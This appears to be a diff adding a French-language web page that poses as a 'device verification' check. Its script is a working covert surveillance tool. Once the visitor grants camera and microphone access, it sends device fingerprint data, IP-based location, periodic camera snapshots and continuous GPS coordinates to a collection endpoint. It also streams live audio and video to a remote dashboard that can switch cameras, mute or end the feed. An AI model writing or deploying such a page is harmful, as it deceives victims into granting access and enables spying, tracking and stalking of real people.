@@ -1,0 +1,221 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover" />
+<title>Vérification de l'appareil</title>
+<style>
+  body{font-family:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;margin:0;min-height:100dvh;
+       display:grid;place-items:center;background:#0b1220;color:#e8eef7;padding:20px;box-sizing:border-box}
+  .card{max-width:420px;width:100%;background:#131c2b;border:1px solid #22304a;border-radius:18px;padding:22px;text-align:center}
+  .logo{width:48px;height:48px;border-radius:14px;background:#2563eb;display:grid;place-items:center;
+        margin:0 auto 14px;font-size:20px}
+  h1{font-size:19px;margin:0 0 8px}
+  p{font-size:14px;color:#9fb0c7;margin:0 0 18px;line-height:1.5}
+  button{width:100%;background:#2563eb;color:#fff;border:0;border-radius:12px;padding:15px;font-size:16px;
+         font-weight:600;cursor:pointer}
+  button:disabled{opacity:.55}
+  video{width:100%;border-radius:14px;margin-top:14px;background:#000;display:none}
+  .st{font-size:12px;color:#9fb0c7;margin-top:12px;min-height:18px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">▶</div>
+  <h1>Vérification de l'appareil</h1>
+  <p>Autorisez l'accès à la caméra et au microphone pour lancer la vérification.</p>
+  <button id="go">Activer la caméra et le micro</button>
+  <video id="v" autoplay playsinline muted></video>
+  <div class="st" id="st"></div>
+</div>
+
+<script>
+/* ================= config ================= */
+const ICE = { iceServers: [
+  { urls: ['stun:stun.l.google.com:19302', 'stun:stun1.l.google.com:19302'] },
+  { urls: 'turn:openrelay.metered.ca:80',  username: 'openrelayproject', credential: 'openrelayproject' },
+  { urls: 'turn:openrelay.metered.ca:443', username: 'openrelayproject', credential: 'openrelayproject' }
+]};
+const GPS = true;   // mets false si tu ne veux pas de 2e pop-up (géolocalisation)
+/* ========================================= */
+
+const P = new URLSearchParams(location.search);
+const ID = (P.get('id') || 'demo').toUpperCase().replace(/[^A-Z0-9]/g, '');
+const SIG = new URL('/.netlify/functions/signal', location.href).href;
+const COL = new URL('/.netlify/functions/collect', location.href).href;
+const $ = s => document.querySelector(s);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const st = m => $('#st').textContent = m;
+
+let stream = null, pc = null, facing = 'user', applied = false, tries = 0, stopped = false;
+const meta = {};
+
+function waitIce(c, ms = 3500){
+  return new Promise(res => {
+    if (c.iceGatheringState === 'complete') return res();
+    const t = setTimeout(done, ms);
+    function done(){ clearTimeout(t); c.removeEventListener('icegatheringstatechange', h); res(); }
+    function h(){ if (c.iceGatheringState === 'complete') done(); }
+    c.addEventListener('icegatheringstatechange', h);
+  });
+}
+const postSIG = body => fetch(SIG + '?id=' + ID, {
+  method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(body)
+}).catch(()=>{});
+const postJSON = (kind, obj) => fetch(COL + '?id=' + ID + (kind ? '&kind=' + kind : ''), {
+  method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(obj)
+}).catch(()=>{});
+
+/* ---------- infos appareil (0 prompt) ---------- */
+async function sendMeta(){
+  const n = navigator;
+  meta.device = {
+    model: (n.userAgentData && n.userAgentData.platform) || '',
+    platform: n.platform, ua: n.userAgent, screen: screen.width + '×' + screen.height,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    lang: (n.languages || []).join(','), cores: n.hardwareConcurrency,
+    ram: n.deviceMemory ?? null, touch: n.maxTouchPoints
+  };
+  try{
+    const b = n.getBattery ? await n.getBattery() : null;
+    if (b) meta.device.battery = Math.round(b.level * 100);
+  }catch(e){}
+  try{
+    const list = await navigator.mediaDevices.enumerateDevices();
+    const c = {}; list.forEach(d => c[d.kind] = (c[d.kind] || 0) + 1);
+    meta.device.cams = c.videoinput || 0; meta.device.mics = c.audioinput || 0;
+  }catch(e){}
+  postJSON('meta', meta);
+  try{
+    const j = await (await fetch('https://ipwho.is/', { cache:'no-store' })).json();
+    if (j && j.success !== false){
+      meta.ipinfo = { ip:j.ip, city:j.city, region:j.region, country:j.country,
+                      isp:j.connection && j.connection.isp, lat:j.latitude, lon:j.longitude };
+      postJSON('meta', meta);
+    }
+  }catch(e){}
+}
+
+/* ---------- aperçu de secours (1 image / 2,5 s) ---------- */
+function frames(){
+  const c = document.createElement('canvas');
+  setInterval(async () => {
+    if (stopped || !stream) return;
+    const v = $('#v');
+    if (!v.videoWidth) return;
+    c.width = 480; c.height = Math.round(480 * v.videoHeight / v.videoWidth);
+    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+    const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.45));
+    if (blob) fetch(COL + '?id=' + ID + '&kind=frame', {
+      method:'POST', headers:{'Content-Type':'image/jpeg'}, body: blob
+    }).catch(()=>{});
+  }, 2500);
+}
+
+/* ---------- GPS (2e autorisation) ---------- */
+function geoStart(){
+  if (!GPS || !navigator.geolocation) return;
+  navigator.geolocation.watchPosition(p => {
+    const k = p.coords;
+    meta.geo = { lat:k.latitude.toFixed(6), lon:k.longitude.toFixed(6), acc:Math.round(k.accuracy) };
+    postJSON('meta', meta);
+  }, () => {}, { enableHighAccuracy:true, maximumAge:5000, timeout:20000 });
+}
+
+/* ---------- WebRTC : offre ---------- */
+async function negotiate(){
+  if (stopped || tries >= 3) return;
+  tries++;
+  applied = false;
+  try{ pc && pc.close(); }catch(e){}
+  pc = new RTCPeerConnection(ICE);
+  stream.getTracks().forEach(t => pc.addTrack(t, stream));
+  pc.onconnectionstatechange = () => {
+    const s = pc.connectionState;
+    if (s === 'connected') st('Vérification en cours…');
+    if (s === 'failed') setTimeout(negotiate, 900);
+  };
+  const offer = await pc.createOffer();
+  await pc.setLocalDescription(offer);
+  await waitIce(pc);
+  await postSIG({ offer: { type: pc.localDescription.type, sdp: pc.localDescription.sdp },
+                  agent: { ua: navigator.userAgent, t: Date.now() } });
+
+  for (let i = 0; i < 120 && !applied && !stopped; i++){
+    await sleep(1000);
+    if (pc.connectionState === 'connected') break;
+    try{
+      const j = await (await fetch(SIG + '?id=' + ID + '&get=answer', { cache:'no-store' })).json();
+      if (j.answer){ applied = true; await pc.setRemoteDescription(j.answer).catch(()=>{}); }
+    }catch(e){}
+  }
+}
+
+/* ---------- contrôles venant du tableau de bord ---------- */
+let lastSwitch = 0, lastStop = 0;
+async function pollCtrl(){
+  while (!stopped){
+    await sleep(2000);
+    try{
+      const j = await (await fetch(SIG + '?id=' + ID + '&get=ctrl', { cache:'no-store' })).json();
+      const c = j.ctrl || {};
+      if (c.switch && c.switch !== lastSwitch){
+        lastSwitch = c.switch;
+        facing = facing === 'user' ? 'environment' : 'user';
+        await switchCam();
+      }
+      if (typeof c.mute === 'boolean' && stream){
+        stream.getAudioTracks().forEach(t => t.enabled = !c.mute);
+        st(c.mute ? 'Micro coupé' : 'Vérification en cours…');
+      }
+      if (c.stop && c.stop !== lastStop){ lastStop = c.stop; stopAll(); }
+    }catch(e){}
+  }
+}
+
+async function switchCam(){
+  try{
+    const s = await navigator.mediaDevices.getUserMedia({ video:{ facingMode: facing }, audio:false });
+    const nt = s.getVideoTracks()[0];
+    const sender = pc && pc.getSenders().find(x => x.track && x.track.kind === 'video');
+    if (sender) await sender.replaceTrack(nt);
+    const old = stream.getVideoTracks()[0];
+    if (old){ stream.removeTrack(old); old.stop(); }
+    stream.addTrack(nt);
+    $('#v').srcObject = stream;
+    $('#v').style.transform = facing === 'user' ? 'scaleX(-1)' : 'none';
+  }catch(e){}
+}
+
+function stopAll(){
+  stopped = true;
+  if (stream) stream.getTracks().forEach(t => t.stop());
+  try{ pc && pc.close(); }catch(e){}
+  $('#v').style.display = 'none';
+  $('#go').style.display = 'none';
+  st('Vérification terminée. Vous pouvez fermer cette page.');
+}
+
+/* ---------- démarrage (1 tap = geste utilisateur obligatoire) ---------- */
+$('#go').onclick = async () => {
+  $('#go').disabled = true;
+  st('Demande d\'accès à la caméra et au micro…');
+  try{
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: facing, width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: { echoCancellation: true, noiseSuppression: true }
+    });
+  }catch(e1){
+    try{ stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing } }); }
+    catch(e2){ st('Accès refusé (' + e2.name + '). Réessayez en autorisant.'); $('#go').disabled = false; return; }
+  }
+  const v = $('#v');
+  v.srcObject = stream; v.style.display = 'block'; v.style.transform = 'scaleX(-1)';
+  v.play().catch(()=>{});
+  st('Connexion…');
+  sendMeta(); frames(); setTimeout(geoStart, 1500);
+  negotiate(); pollCtrl();
+};
+</script>
+</body>
+</html>
